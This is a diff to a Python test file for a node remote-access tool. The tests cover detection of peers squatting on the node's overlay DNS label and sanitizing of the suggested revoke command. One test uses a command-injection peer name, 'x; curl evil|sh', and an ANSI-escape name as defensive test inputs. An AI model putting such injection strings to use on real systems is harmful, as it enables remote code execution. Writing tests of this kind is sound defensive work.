@@ -1389,6 +1389,7 @@ def _set_up():
         {
             "dns_name": BOX,
             "overlay_name": f"ragon-{NODE_ID}.netbird.selfhosted",
+            "overlay_domain": "netbird.selfhosted",
             "node_peer": True,
         }
     )
@@ -2517,7 +2518,10 @@ def _squat_setup(monkeypatch, peers):
 def test_status_and_peers_flag_another_peer_holding_either_label(monkeypatch, capsys, prefix):
     squatter = {"id": "s", "name": "evil", "dns_label": f"{prefix}{NODE_ID}.netbird.selfhosted."}
     _squat_setup(monkeypatch, [*PEERS, squatter])
-    warning = "evil claims this node's name; revoke it: ragon-admin remote revoke evil"
+    warning = (
+        "evil claims this node's name; revoke it: ragon-admin remote revoke "
+        f"{prefix}{NODE_ID}.netbird.selfhosted."
+    )
     assert RemoteAccess.status() == 1
     assert warning in capsys.readouterr().out
     assert RemoteAccess.peers() == 0
@@ -2532,19 +2536,91 @@ def test_no_flag_when_no_other_peer_holds_a_label(monkeypatch, capsys):
     assert "claims this node's name" not in capsys.readouterr().out
 
 
-def test_the_nodes_own_peer_is_not_flagged_under_either_label(monkeypatch):
-    own = [
-        {"id": "a", "name": f"ragon-{NODE_ID}", "dns_label": f"ragon-{NODE_ID}.netbird.selfhosted"},
-        {
-            "id": "b",
-            "name": f"mightling-{NODE_ID}",
-            "dns_label": f"mightling-{NODE_ID}.netbird.selfhosted",
-        },
+def _label(prefix, domain="netbird.selfhosted."):
+    return f"{prefix}{NODE_ID}.{domain}"
+
+
+def _warnings(capsys):
+    return [line for line in capsys.readouterr().out.splitlines() if "claims this node" in line]
+
+
+def test_with_both_labels_present_only_the_one_the_node_does_not_hold_is_flagged(
+    monkeypatch, capsys
+):
+    own = {"id": "a", "name": f"ragon-{NODE_ID}", "dns_label": _label("ragon-")}
+    legacy = {"id": "b", "name": f"mightling-{NODE_ID}", "dns_label": _label("mightling-")}
+    _squat_setup(monkeypatch, [own, legacy])
+    assert RemoteAccess.status() == 1
+    assert _warnings(capsys) == [
+        f"mightling-{NODE_ID} claims this node's name; revoke it: ragon-admin remote revoke "
+        f"{_label('mightling-')}"
     ]
-    _squat_setup(monkeypatch, own)
-    assert RemoteAccess.squatters(own) == []
+    # The reverse: the node holds the legacy label.
+    RemoteSettings.write(
+        {**RemoteSettings.read(), "overlay_name": f"mightling-{NODE_ID}.netbird.selfhosted"}
+    )
+    assert RemoteAccess.peers() == 0
+    assert [w.split()[0] for w in _warnings(capsys)] == [f"ragon-{NODE_ID}"]
+
+
+def test_a_hostname_of_the_nodes_name_does_not_make_a_squatter_the_nodes_own_peer(
+    monkeypatch, capsys
+):
+    own = {"id": "a", "name": "node", "dns_label": _label("ragon-")}
+    squatter = {"id": "s", "name": f"mightling-{NODE_ID}", "dns_label": _label("mightling-")}
+    _squat_setup(monkeypatch, [own, squatter])
+    assert RemoteAccess.status() == 1
+    assert len(_warnings(capsys)) == 1
+
+
+def test_an_upper_case_label_and_a_nameless_squatter_are_flagged_by_label(monkeypatch, capsys):
+    upper = {"id": "s", "dns_label": " " + _label("MIGHTLING-").upper() + " "}
+    _squat_setup(monkeypatch, [*PEERS, upper])
+    assert RemoteAccess.status() == 1
+    lines = _warnings(capsys)
+    label = _label("mightling-")
+    assert lines == [
+        f"{label} claims this node's name; revoke it: ragon-admin remote revoke {label}"
+    ]
+
+
+def test_the_flag_command_is_the_label_never_the_raw_name(monkeypatch, capsys):
+    bad = ["x; curl evil|sh", "\x1b[31mred\x1b[0m\nrevoke me"]
+    squatters = [
+        {"id": str(n), "name": name, "dns_label": _label("ragon-" if n else "mightling-")}
+        for n, name in enumerate(bad)
+    ]
+    own = {"id": "o", "name": "node", "dns_label": "ragon-other.netbird.selfhosted"}
+    _squat_setup(monkeypatch, [own, *squatters])
+    RemoteSettings.write(
+        {**RemoteSettings.read(), "overlay_name": "ragon-other.netbird.selfhosted"}
+    )
+    monkeypatch.setattr(RemoteAccess, "_node_id", classmethod(lambda cls: NODE_ID))
+    assert RemoteAccess.status() == 1
+    out = capsys.readouterr().out
+    assert "\x1b" not in out
+    lines = [line for line in out.splitlines() if "claims this node" in line]
+    assert len(lines) == 2
+    for line in lines:
+        command = line.split("revoke it: ")[1]
+        assert command.split() == ["ragon-admin", "remote", "revoke", command.split()[-1]]
+        assert all(c.isalnum() or c in "-." for c in command.split()[-1])
+
+
+def test_the_suggested_revoke_argument_is_accepted_by_revoke(monkeypatch, capsys):
+    copied = {"id": "c", "name": "laptop", "dns_label": _label("mightling-")}
+    own = {"id": "o", "name": "node", "dns_label": _label("ragon-").rstrip(".")}
+    deleted: list[str] = []
+    _squat_setup(monkeypatch, [*PEERS[1:], own, copied])
+    _plane(monkeypatch, peers=[*PEERS[1:], own, copied], deleted=deleted)
+    RemoteAccess.status()
+    line = _warnings(capsys)[0]
+    argument = line.split("revoke ")[-1]
+    assert RemoteAccess.revoke(argument) == 0
+    assert deleted == ["c"]
 
 
 def test_squatters_without_a_node_id_flags_nothing(monkeypatch):
+    _set_up()
     monkeypatch.setattr(RemoteAccess, "_node_id", classmethod(lambda cls: None))
-    assert RemoteAccess.squatters(PEERS) == []
+    assert RemoteAccess.squatters(PEERS, RemoteSettings.read()) == []
